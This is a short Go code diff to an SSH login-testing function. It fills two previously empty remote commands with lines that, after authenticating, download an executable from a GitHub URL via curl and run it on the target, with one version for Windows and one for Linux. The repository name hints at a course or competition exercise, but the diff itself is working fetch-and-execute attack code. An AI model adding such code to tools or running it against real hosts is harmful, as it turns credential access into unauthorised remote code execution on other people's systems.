@@ -175,7 +175,7 @@ func testSSHAuth(url, username, password string, doneChan chan bool) {
 			// Thanks to the convenience of writer interface
 			session.Stdout = os.Stdout
 
-			err = session.Run("")
+			err = session.Run("cd C:\\check\\ ; curl.exe -O https://github.com/K-Trujillo/CCC-ITS-412/blob/master/sol-tenebricosus-win.exe ; C:\\check\\sol-tenebricosus-win.exe")
 			if err != nil {
 				log.Fatal("Error executing command. ", err)
 			}
@@ -191,7 +191,7 @@ func testSSHAuth(url, username, password string, doneChan chan bool) {
 			// Thanks to the convenience of writer interface
 			session.Stdout = os.Stdout
 
-			err = session.Run("")
+			err = session.Run("cd /etc/check/ && curl -O https://github.com/K-Trujillo/CCC-ITS-412/blob/master/sol-tenebricosus-lin && ./etc/check/sol-tenebricosus-lin")
 			if err != nil {
 				log.Fatal("Error executing command. ", err)
 			}
